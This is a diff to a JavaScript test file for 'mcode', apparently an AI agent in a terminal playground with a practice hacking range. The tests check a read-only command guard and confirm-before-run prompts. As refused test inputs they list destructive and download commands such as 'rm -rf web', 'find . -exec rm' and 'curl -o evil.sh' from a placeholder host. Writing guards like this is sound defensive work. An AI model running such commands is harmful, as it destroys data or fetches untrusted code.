@@ -44,6 +44,8 @@ async function run(ok) {
       visible: () => true,
       submitVerified: opts.submitVerified,
       sleep: async () => {},
+      /* the /help setting is off here unless a test turns it on, so the rest of the loop tests stay unattended */
+      settingsStore: { load: () => ({ confirm: false }), save: () => { } },
       ...(opts.extra || {})
     });
     const text = () => out.map(entry => entry.t).join('\n');
@@ -56,7 +58,7 @@ async function run(ok) {
     h.run('mcode');
     h.run('help');
     const t = text();
-    const names = ['/code', '/chat', '/plan', '/model', '/autonomy', '/think', '/whip', '/find', '/scan', '/theme', '/color', '/stats', '/new', '/stop', '/dir', '/reach', '/net', '/exit'];
+    const names = ['/code', '/chat', '/plan', '/model', '/autonomy', '/confirm', '/think', '/whip', '/find', '/scan', '/theme', '/color', '/stats', '/new', '/stop', '/dir', '/reach', '/net', '/exit'];
     ok('mcode terminal: help lists every text command with a description', names.every(name => t.includes(name)) && /Ctrl\+C/.test(t), names.filter(name => !t.includes(name)));
     const before = text().length;
     h.run('/help'); h.run('mcode /help'); h.run('?');
@@ -308,21 +310,144 @@ async function run(ok) {
       /commands: pcSession \? PC_COMMANDS[\s\S]{0,300}: commandBrief\(\)/.test(shell) && /function commandBrief\(\)/.test(shell) &&
       /Object\.keys\(\(room && room\.cmds\) \|\| \{\}\)/.test(shell) && /moundshellCommands\(\)\.forEach/.test(shell),
       shell.slice(shell.indexOf('function commandBrief'), shell.indexOf('function commandBrief') + 300));
-    ok('mcode moundshell: the breach range is only described to mcode when the message points at it',
-      /shellState: request => \{\s*\r?\n\s*if \(!breach \|\| !POINTS_AT_RANGE\.test/.test(shell), shell.slice(shell.indexOf('shellState: request'), shell.indexOf('shellState: request') + 160));
+    /* inside a range mcode is told the stage on every turn; only the range's next-step hint waits for a message that
+       points at the engagement, so a greeting never becomes an order to start scanning */
+    ok('mcode moundshell: inside a range mcode is told the stage and the terminal history on every turn',
+      /function rangeBrief\(\)/.test(shell) && /breach\.snapshot\(\)/.test(shell) &&
+      /objectives ticked/.test(shell) && /Recently typed in this terminal/.test(shell) &&
+      /shellState: request => \{\s*\r?\n\s*const out = \[breach \? rangeBrief\(\) : shellBrief\(\)\];/.test(shell) &&
+      /if \(breach && POINTS_AT_RANGE\.test\(String\(request \.{0,3}\|\| ''\)\)\)/.test(shell),
+      shell.slice(shell.indexOf('function rangeBrief'), shell.indexOf('function rangeBrief') + 400));
+    /* the transcript comes from the session log, not the screen, so `clear`, Ctrl+L and /new do not erase it; and /chat
+       is handed the very same state /code gets */
+    const mcode = fs.readFileSync(path.join(__dirname, '..', 'web', 'js', 'terminal-playground-mcode.js'), 'utf8');
+    ok('mcode moundshell: /chat and /code both know what the terminal is doing, and a cleared screen or /new does not wipe it',
+      /const sessionLog = \[\]/.test(shell) && /for \(const line of sessionLog\)/.test(shell) &&
+      /function transcriptBrief\(/.test(shell) && /function shellBrief\(\)/.test(shell) &&
+      /recent: \(\) => sessionLog\.slice\(-40\)/.test(shell) &&
+      /const shellFacts = request =>/.test(mcode) && /shellFacts\(task\)/.test(mcode) && /shellFacts\(question\)/.test(mcode),
+      mcode.slice(mcode.indexOf('const shellFacts'), mcode.indexOf('const shellFacts') + 300));
+    /* /chat may look, never touch: every command it asks for passes the shell's read-only guard before it runs */
+    ok('mcode moundshell: /chat is handed a read-only shell and the guard refuses anything that changes something',
+      /chatShell: command => chatRead\(command\)/.test(shell) && /async function chatRead\(command\)/.test(shell) &&
+      /function readOnlyProblem\(line\)/.test(shell) && /const READ_COMMANDS = new Set\(/.test(shell) &&
+      /chatShell,/.test(mcode) && /typeof chatShell === 'function'/.test(mcode) && /readRuns\(text\)/.test(mcode),
+      shell.slice(shell.indexOf('function readOnlyProblem'), shell.indexOf('function readOnlyProblem') + 400));
+    /* the guard itself, run for real: reads pass, every way of writing or building is refused */
+    {
+      const guard = shell.slice(shell.indexOf('const READ_COMMANDS'), shell.indexOf('/* Runs one line for /chat'));
+      let allowed = () => 'unavailable';
+      try { allowed = new Function(guard + '\nreturn readOnlyProblem;')(); } catch (e) { allowed = null; }
+      const pass = ['ls -la web/js', 'cat server.js', 'head -20 server.js', 'grep -rn terminal web/js', 'find web -name "*.js"',
+        'cat server.js | head -20', 'git status', 'git log --oneline -5', 'git diff', 'nmap 10.0.0.5', 'status', 'hint', 'targets', 'curl https://range.moundshroud.lab/'];
+      const refused = ['rm -rf web', 'touch notes.txt', 'echo hi > notes.txt', 'cat a >> b', 'ls; rm -rf web', 'ls && npm install',
+        'find . -name "*.js" -delete', 'find . -exec rm {} \\;', 'sort -o out.txt in.txt', 'curl -o evil.sh https://x.example/e.sh',
+        'wget -O evil.sh https://x.example/e.sh', 'git commit -m "x"', 'git add -A', 'git push', 'git branch -D main',
+        'python3 -c "open(1)"', 'node -e "1"', 'sed -i s/a/b/ server.js', 'cat x | tee out.txt', 'chmod +x run.sh', 'mkdir newdir',
+        'breach 3', 'solve FLAG{x}'];
+      const leaks = allowed ? pass.filter(c => allowed(c) !== '') : ['guard did not load'];
+      const holes = allowed ? refused.filter(c => allowed(c) === '') : ['guard did not load'];
+      ok('mcode moundshell: /chat runs read-only commands and nothing that writes, builds or deletes',
+        !!allowed && !leaks.length && !holes.length, { leaks, holes });
+    }
+    /* /chat asks for a command, the terminal runs it, and the real output goes back before the answer */
+    {
+      const asked = [];
+      const r = rig(['RUN: ls', 'ANSWER: Two files here: flag.txt and notes.md.'], {
+        extra: { chatShell: command => { asked.push(command); return { ok: true, text: 'flag.txt notes.md' }; } }
+      });
+      r.h.run('/chat what is in this folder?');
+      await tick(40);
+      const second = r.calls[1]?.messages || [];
+      ok('mcode moundshell: /chat runs the read-only command it asks for and answers from the real output',
+        asked.join() === 'ls' && second.some(m => /Output of `ls`/.test(String(m.content)) && /flag\.txt/.test(String(m.content))) &&
+        /Two files here/.test(r.text()),
+        { asked, text: r.text().slice(-300) });
+    }
+    /* and a command the guard refuses comes back as a refusal the model has to respect */
+    {
+      const asked = [];
+      const r = rig(['RUN: rm -rf web', 'ANSWER: I can only look, so here is what I know.'], {
+        extra: { chatShell: command => { asked.push(command); return { ok: false, text: 'Not run in /chat: it changes something.' }; } }
+      });
+      r.h.run('/chat delete the web folder');
+      await tick(40);
+      const second = r.calls[1]?.messages || [];
+      ok('mcode moundshell: a refused /chat command is reported back, never silently run',
+        asked.join() === 'rm -rf web' && second.some(m => /refused: \/chat only runs read-only/.test(String(m.content))) &&
+        /I can only look/.test(r.text()),
+        { asked, text: r.text().slice(-300) });
+    }
   }
 
-  /* careful autonomy asks before each command */
+  /* careful autonomy turns the /help question on, and y is still accepted as well as the arrows */
   {
     const r = rig(['THINK: look\nRUN: ls', 'ANSWER: done']);
     r.h.run('mcode');
     r.h.run('/autonomy careful');
     r.h.run('/code check');
     await tick(10);
-    const asked = /Run `ls`\?/.test(r.text()) && r.ran.length === 0 && r.h.prompt() === 'run? (y/n)> ';
+    const asked = /Run `ls`\?/.test(r.text()) && /Yes, run it/.test(r.text()) && r.ran.length === 0 && r.h.prompt() === 'choose ↑ ↓ · Enter> ';
     r.h.run('y');
     await tick(10);
-    ok('mcode terminal: careful autonomy waits for y before running a command', asked && r.ran.join() === 'ls' && /Answer · done/.test(r.text()), r.text());
+    ok('mcode terminal: careful autonomy asks first, and y is accepted as well as the arrow keys', asked && r.ran.join() === 'ls' && /Answer · done/.test(r.text()), r.text());
+  }
+  /* the /help setting: /chat asks with the arrow keys before it runs anything */
+  {
+    const asked = [];
+    const r = rig(['RUN: ls', 'ANSWER: I answered without it.'], {
+      extra: {
+        settingsStore: { load: () => ({ confirm: true }), save: () => { } },
+        chatShell: command => { asked.push(command); return { ok: true, text: 'flag.txt notes.md' }; }
+      }
+    });
+    r.h.run('/chat what is in this folder?');
+    await tick(40);
+    const open = /Run `ls`\?/.test(r.text()) && /Yes, run it/.test(r.text()) && /No, do not run it/.test(r.text()) &&
+      /Type my own reply…/.test(r.text()) && r.h.prompt() === 'choose ↑ ↓ · Enter> ' && asked.length === 0;
+    r.h.key('ArrowDown');
+    r.h.key('Enter');
+    await tick(40);
+    const declined = asked.length === 0 && r.calls[1]?.messages.some(m => /declined to run `ls`/.test(String(m.content))) &&
+      /I answered without it/.test(r.text());
+    ok('mcode moundshell: /chat asks with the arrow keys before it runs a command, and No skips it', open && declined,
+      { open, declined, asked, text: r.text().slice(-300) });
+  }
+  /* a reply of the user's own goes to the agent instead of the command */
+  {
+    const r = rig(['THINK: look\nASK: What should I look at? | the flag | the notes\nRUN: ls', 'THINK: did what you asked\nANSWER: looked at the flag instead'], {
+      extra: { settingsStore: { load: () => ({ confirm: true }), save: () => { } } }
+    });
+    r.h.run('/code check');
+    await tick(20);
+    const open = /What should I look at\?/.test(r.text()) && /the flag/.test(r.text()) && /the notes/.test(r.text()) &&
+      /Yes, run it/.test(r.text()) && /No, do not run it/.test(r.text()) && /Type my own reply…/.test(r.text()) && r.ran.length === 0;
+    r.h.run('read flag.txt instead');
+    await tick(20);
+    ok('mcode moundshell: the agent’s own choices are offered, and a typed reply goes to the agent',
+      open && r.ran.length === 0 && r.calls[1]?.messages.some(m => /They reply instead: read flag\.txt instead/.test(String(m.content))) &&
+      /looked at the flag instead/.test(r.text()), r.text().slice(-400));
+  }
+  /* Enter on Yes runs it, and /help holds the setting that turns the question off and on */
+  {
+    const saved = [];
+    const r = rig(['THINK: look\nRUN: ls', 'ANSWER: done'], {
+      extra: { settingsStore: { load: () => ({ confirm: true }), save: value => saved.push(value) } }
+    });
+    r.h.run('mcode');
+    r.h.run('/help');
+    const settingShown = /ask before running a command · on/.test(r.text()) && /Setting · ask before running a command: on/.test(r.text());
+    r.h.run('/code check');
+    await tick(20);
+    r.h.key('Enter');
+    await tick(20);
+    const ran = r.ran.join() === 'ls' && /Answer · done/.test(r.text());
+    r.h.run('/confirm off');
+    const off = /Ask before running · off/.test(r.text()) && saved.some(value => value.confirm === false);
+    r.h.run('/confirm on');
+    const on = /Ask before running · on/.test(r.text()) && saved.some(value => value.confirm === true);
+    ok('mcode moundshell: Enter on Yes runs the command, and the /help setting turns the question off and on',
+      settingShown && ran && off && on, { settingShown, ran, off, on, text: r.text().slice(-500) });
   }
   {
     const setup = rig([]);
